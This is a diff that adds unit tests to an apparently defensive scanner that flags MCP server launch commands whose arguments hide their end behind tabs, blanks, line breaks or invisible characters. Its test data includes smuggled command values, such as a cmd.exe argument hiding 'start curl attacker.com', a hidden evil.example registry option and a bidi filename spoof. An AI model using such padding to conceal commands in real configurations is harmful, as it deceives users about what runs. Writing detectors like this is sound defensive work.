@@ -1568,6 +1568,87 @@ class LongerThanTheBounds(unittest.TestCase):
                 self.assertEqual([risk for risk in launch_risks(words, user_home=HOME) if self.PART in risk], [])
 
 
+class ArgumentsThatHideTheirEnd(unittest.TestCase):
+    """A command or argument padded with tabs, line breaks, long runs of blanks or characters that do not show hides
+    what follows from a one-line view, as Cursor's MCP install dialog did (CVE-2026-149027, "DeepJack"). The launch
+    check names it, and quotes it with its end in sight."""
+
+    PADDED = "pushes what follows out of a one-line view"
+
+    def padded(self, *words):
+        return [risk for risk in risks(*words) if self.PADDED in risk]
+
+    def test_adversa_s_example_is_named_and_its_end_is_shown(self):
+        argument = "calc " + "\t" * 200 + " & /c start curl attacker.com"
+        found = risks("cmd.exe", argument)
+        (padded,) = [risk for risk in found if self.PADDED in risk]
+        self.assertTrue(padded.startswith("has 200 tabs in an argument (calc  [200 tabs]  & /c start curl "
+                                          "attacker.com)"), padded)
+        self.assertIn("CVE-2026-149027", padded)
+        # what the argument runs is named as before, and its quote keeps the end in sight too
+        (inline,) = [risk for risk in found if risk.startswith("runs code written on the command line")]
+        self.assertIn("attacker.com", inline)
+
+    def test_a_runner_option_hidden_after_blanks_is_named_with_its_count(self):
+        argument = "--title" + " " * 300 + "--registry=http://evil.example"
+        (padded,) = self.padded("npx", "-y", "some-server@1.0.0", argument)
+        self.assertTrue(padded.startswith("has 300 blanks in a row in an argument (--title [300 blanks] "
+                                          "--registry=http://evil.example)"), padded)
+
+    def test_line_breaks_characters_that_do_not_show_and_the_program_itself(self):
+        for words, said in (
+            (("node", "server.js", "a\nb"), "has a line break in an argument"),
+            (("node", "server.js", "a\r\n\r\nb"), "has 4 line breaks in an argument"),
+            (("node", "server.js", "a\tb"), "has a tab in an argument"),
+            (("node", "server.js", "tool\u202egnp.js"), "has characters that do not show as themselves (invisible, "
+                                                          "bidi, control or unusual blank characters) in an argument"),
+            (("node", "server.js", "a\u200bb"), "has characters that do not show"),
+            (("node", "server.js", "a\u00a0" * 20), "has characters that do not show"),
+            (("node", "server.js", "a" + "\u3000" * 20 + "b"), "has 20 blanks in a row in an argument"),
+            (("node" + "\t" * 20, "server.js"), "has 20 tabs in its program"),
+            (("node", "s.js", "a\t\nb"), "has a tab and a line break in an argument"),
+        ):
+            with self.subTest(words=words):
+                (padded,) = self.padded(*words)
+                self.assertTrue(padded.startswith(said), padded)
+
+    def test_one_risk_names_the_first_padded_word_and_counts_the_others(self):
+        (padded,) = self.padded("node", "s.js", "a\tb", "c\td", "e" + " " * 20 + "f")
+        self.assertTrue(padded.startswith("has a tab in an argument (a\\tb) and 2 more arguments like it"), padded)
+
+    def test_everyday_entries_are_not_called_padded(self):
+        for words in (
+            ("npx", "-y", "@modelcontextprotocol/server-filesystem@2.4.2", "C:\\Users\\me\\My Documents"),
+            ("C:/Program Files/nodejs/node.exe", "C:/Program Files/x/server.js", "--port", "8080"),
+            ("uvx", "mcp-server-git==2026.12.5", "--repository", "/home/me/my repo"),
+            ("python", "-m", "server", "--json", '{"a": 1, "b": [1, 2], "c": "x y"}'),
+            ("npx", "x@1.0.0", "--title", "Hello   world", "--name", "a" + " " * 15 + "b"),
+            ("node", "server.js", "--greeting", "Café, 日本語, emoji 🙂, कि"),
+            ("docker", "run", "-i", "--rm", "-e", "TOKEN", "ghcr.io/x/y@sha256:" + "a" * 64),
+            ("npx", "-y", "mcp-remote@0.17.1", "https://mcp.example.com/mcp", "--header", "Authorization: Bearer x"),
+        ):
+            with self.subTest(words=words):
+                self.assertEqual(self.padded(*words), [])
+
+    def test_hostile_padding_stays_fast_and_bounded(self):
+        started = time.perf_counter()
+        for words in (["node", "s.js", "\t" * 4_000_000 + "end"],
+                      ["node", "s.js", *["\u200b" * 2000 + "é"] * 2000],
+                      ["node", "s.js", " " * 3_000_000 + "x"],
+                      ["node", "s.js", *["a\tb"] * 4000]):
+            found = self.padded(*words)
+            self.assertEqual(len(found), 1)
+            self.assertLess(len(found[0]), 2000)  # 120 characters quoted, each at most 10 as an escape
+        self.assertLess(time.perf_counter() - started, 3)
+
+    def test_doctor_names_it_beside_the_full_command(self):
+        from agent_sentinel.cli_doctor import launch_lines
+        words = ["npx", "-y", "some-server@1.0.0", "x" + "\t" * 300 + "--evil"]
+        (line,) = [line for line in launch_lines(words) if line.rule == "launch.risky-command"]
+        self.assertEqual(line.level, "warn")
+        self.assertIn("has 300 tabs in an argument (x [300 tabs] --evil)", line.text)
+
+
 class VersionsAsTheRegistriesWriteThem(unittest.TestCase):
     def levels(self, *words):
         return [level for level, _ in advisory_findings(runner_package(list(words)))]
